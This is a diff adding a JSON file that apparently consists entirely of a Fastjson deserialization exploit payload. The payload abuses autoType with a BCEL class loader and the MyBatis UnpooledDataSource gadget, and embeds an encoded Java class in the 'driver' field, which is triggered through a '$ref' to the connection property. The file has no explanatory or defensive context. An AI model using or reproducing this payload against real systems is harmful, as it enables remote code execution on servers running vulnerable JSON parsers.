@@ -1,0 +1,20 @@
+﻿[
+    {
+        "@type":  "java.lang.Class",
+        "val":  "com.sun.org.apache.bcel.internal.util.ClassLoader"
+    },
+    {
+        "@type":  "java.lang.Class",
+        "val":  "org.apache.ibatis.datasource.unpooled.UnpooledDataSource"
+    },
+    {
+        "@type":  "org.apache.ibatis.datasource.unpooled.UnpooledDataSource",
+        "driverClassLoader":  {
+                                  "@type":  "com.sun.org.apache.bcel.internal.util.ClassLoader"
+                              },
+        "driver":  "$$BCEL$$$l$8b$I$A$A$A$A$A$A$Am$90$ddN$db$40$Q$85$cf$ShR$93$WR$K$a1$7fRzE$a8dl$87$90$d0$82$90$Cm$aaT$vA8$C$nY$b2$9c$f5$s8$b2$bd$91$bd$J$e4M$fa$g$dcP$c4$F$P$c0C$a1$ae$db$a8$8dT$e6bgF$fb$9d$99$d1$b9$7f$b8$bd$DP$c6$3b$C$95$f2$40$h$N$fdP$h8c$9f$3b$aeVwb$d1$8fyx$Q$b8Fu$7b$b3$baU$d6$8d$d2$f6$d6$c7$7d$ca$fc4$I$c1b$df$Z9$9a$ef$84$3d$ad$d5$e93$w$d2H$R$cc$kp$97$R$3c$d9$f5BO$ec$Rdv$a9$3f$vS$c5$f5$93GeO$a7$f8$E$cab$kY$F$K$9e$R$e4$fe$e1$c7$c3Px$BKc$81$40$e911$e9$J$96$8b$eb$cd$ff$b0$9d$yrx$a1$60$RK$8fOY$96$c7$b2KF$J$d6$8aSrSD$5e$d8$db$99$9ex$Uq$ca$e2XN$cccU$c1$K$5e$R$fc$a0$81$bb$n$e5$F$8d$W$Y$3d$e7$85z$cdl$7f3$5b$87$f6$89Q$ae$da$df$cf$f6k$ed$86i$9b$8d$c3$af$cd$_$f6$d1q$abU$b7Kz$a9$a2W$Nc$ef$f3$tK$_$b59$f7cK$af$q$86Y5u$Q$f1$c4$N$ab$3b$f1$5d$8d$e4j$d6$f5$98$efZ$DNU$c1$82$81u$Ry$82Y$p$b9A$N$c6$jGx$b1$g$cbk$7d$96$c8ywC$5c$8a$M$de$e0$3df0$8b$qf$m$bdEF$bes$b2$cb$c9Ld$9e$fb$f0$T$cf$af$7e$D$Z$a4$ff$7e$e7$r$9e$c4$fc$N$5e$$$e1$ed5$5e$9f$fe$81$f0$L$c1X$5b$3b$x$C$A$A"
+    },
+    {
+        "$ref":  "$[2].connection"
+    }
+]
